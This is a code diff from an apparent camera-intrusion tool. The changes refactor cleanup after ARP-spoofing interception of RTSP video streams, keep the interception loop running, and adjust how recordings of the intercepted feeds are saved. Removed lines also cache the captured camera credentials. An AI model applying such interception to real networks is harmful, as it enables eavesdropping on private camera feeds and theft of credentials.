@@ -1363,78 +1740,74 @@ def _run_rtsp_interception(
                 )
                 opened = _run_intercepted_mirror_viewer(
                     attempt,
-                    args,
+                    stream_args,
                     tui,
                     status_message,
                     on_viewer_ready=activate_mirror_viewer,
                 )
+                cleanup_aux_sidecar()
                 if not opened:
                     return ExitCode.FAILURE
+                mirror_closed_at[stream_key] = time.monotonic()
                 tui.info("Intercepted RTSP session closed")
-                return ExitCode.SUCCESS
+                if exit_on_success:
+                    return ExitCode.SUCCESS
+                tui.start_live(live_message)
+                continue
 
     except KeyboardInterrupt:
         tui.interrupted()
         raise
     finally:
-        for signal_number, previous_handler in previous_signal_handlers.items():
-            try:
-                signal.signal(signal_number, previous_handler)
-            except (OSError, ValueError):
-                pass
-        tui.stop_live()
-        if spoofing_started:
-            tui.warning("Restoring ARP tables and IPv4 forwarding...")
-            tui.start_live("Waiting for ARP restoration to complete...")
-        if interceptor is not None:
-            try:
-                interceptor.shutdown()
-            except Exception:
-                pass
-        restore_safe = True
-        if spoofer is not None:
-            try:
-                result = spoofer.restore_all(camera_ip=camera_ip)
-                restore_safe = result is not False
-            except Exception:
-                restore_safe = False
-        if aux_sidecar_path is not None:
-            try:
-                Path(aux_sidecar_path).unlink(missing_ok=True)
-            except OSError:
-                pass
-        if forwarding_state is not None:
-            arpnet.restore_ip_forwarding(forwarding_state)
-        tui.stop_live()
-        if spoofing_started:
-            if restore_safe:
-                tui.info("ARP tables and IPv4 forwarding restored")
-            else:
-                tui.warning(
-                    "ARP restoration timed out; IPv4 forwarding restored "
-                    "(the active viewer may need to reconnect)"
-                )
-
-    if credentials_attempt is not None:
-        if not args.no_cache:
-            cachedata.upsert_rtsp_success(
-                args.target,
-                port=credentials_attempt.port,
-                username=credentials_attempt.username,
-                password=credentials_attempt.password,
-                path=credentials_attempt.path,
-                protocol=credentials_attempt.protocol,
-                url=credentials_attempt.url,
-            )
-            tui.info2("Saved RTSP credentials to cache")
-        _handle_rtsp_stream(
-            credentials_attempt,
-            args,
-            tui,
-            onvif_credentials=None,
-            warn_rtsp_instability=False,
-        )
-        return ExitCode.SUCCESS
+        # Once cleanup starts, ignore additional CTRL-C presses so ARP
+        # restoration and IPv4 forwarding cleanup are always completed.
+        previous_sigint = None
+        try:
+            if threading.current_thread() is threading.main_thread():
+                previous_sigint = signal.getsignal(signal.SIGINT)
+                signal.signal(signal.SIGINT, signal.SIG_IGN)
+        except (OSError, ValueError):
+            previous_sigint = None
+        try:
+            for signal_number, previous_handler in previous_signal_handlers.items():
+                try:
+                    signal.signal(signal_number, previous_handler)
+                except (OSError, ValueError):
+                    pass
+            tui.stop_live()
+            if spoofing_started:
+                tui.warning("Restoring ARP tables and IPv4 forwarding...")
+                tui.start_live("Waiting for ARP restoration to complete...")
+            if interceptor is not None:
+                try:
+                    interceptor.shutdown()
+                except Exception:
+                    pass
+            restore_safe = True
+            if spoofer is not None:
+                try:
+                    result = spoofer.restore_all(camera_ip=camera_ip)
+                    restore_safe = result is not False
+                except Exception:
+                    restore_safe = False
+            cleanup_aux_sidecar()
+            if forwarding_state is not None:
+                arpnet.restore_ip_forwarding(forwarding_state)
+            tui.stop_live()
+            if spoofing_started:
+                if restore_safe:
+                    tui.info("ARP tables and IPv4 forwarding restored")
+                else:
+                    tui.warning(
+                        "ARP restoration timed out; IPv4 forwarding restored "
+                        "(the active viewer may need to reconnect)"
+                    )
+        finally:
+            if previous_sigint is not None:
+                try:
+                    signal.signal(signal.SIGINT, previous_sigint)
+                except (OSError, ValueError):
+                    pass
 
     return ExitCode.SUCCESS
 
@@ -4637,7 +5010,13 @@ def _capture_rtsp_snapshot(attempt: RtspAttempt, args: argparse.Namespace, tui: 
         if stderr_path is not None:
             stderr_path.unlink(missing_ok=True)
 
-def _record_rtsp_stream(attempt: RtspAttempt, args: argparse.Namespace, tui: TUI) -> None:
+def _record_rtsp_stream(
+    attempt: RtspAttempt,
+    args: argparse.Namespace,
+    tui: TUI,
+    *,
+    propagate_interrupt: bool = False,
+) -> None:
     """
     Record a valid RTSP stream to disk using ffmpeg.
     """
@@ -4684,11 +5063,17 @@ def _record_rtsp_stream(attempt: RtspAttempt, args: argparse.Namespace, tui: TUI
             finalize_error = _finalize_recording_to_mp4(temp_path, output_path, tui)
             if finalize_error is None:
                 _report_saved_recording(output_path, tui)
+                if propagate_interrupt:
+                    raise
                 return
             tui.error("Unable to finalize the recording to MP4 ({detail})", detail=finalize_error)
+            if propagate_interrupt:
+                raise
             return
 
         tui.error("Unable to finalize the recording cleanly")
+        if propagate_interrupt:
+            raise
     finally:
         if stderr_path is not None:
             stderr_path.unlink(missing_ok=True)
@@ -4855,6 +5240,8 @@ def _preview_and_record_rtsp_stream(
     onvif_credentials: tuple[str, str] | None = None,
     recording_attempt: RtspAttempt | None = None,
     on_viewer_ready=None,
+    *,
+    propagate_interrupt: bool = False,
 ) -> None:
     """
     Open the live preview while recording the RTSP stream in background.
@@ -4943,11 +5330,17 @@ def _preview_and_record_rtsp_stream(
             finalize_error = _finalize_recording_to_mp4(temp_path, output_path, tui)
             if finalize_error is None:
                 _report_saved_recording(output_path, tui)
+                if propagate_interrupt:
+                    raise
                 return
             tui.error("Unable to finalize the recording to MP4 ({detail})", detail=finalize_error)
+            if propagate_interrupt:
+                raise
             return
 
         tui.error("Unable to finalize the recording cleanly")
+        if propagate_interrupt:
+            raise
     except subprocess.CalledProcessError:
         _stop_ffmpeg_recording(recorder)
         tui.error("Unable to open the RTSP stream with ffplay")
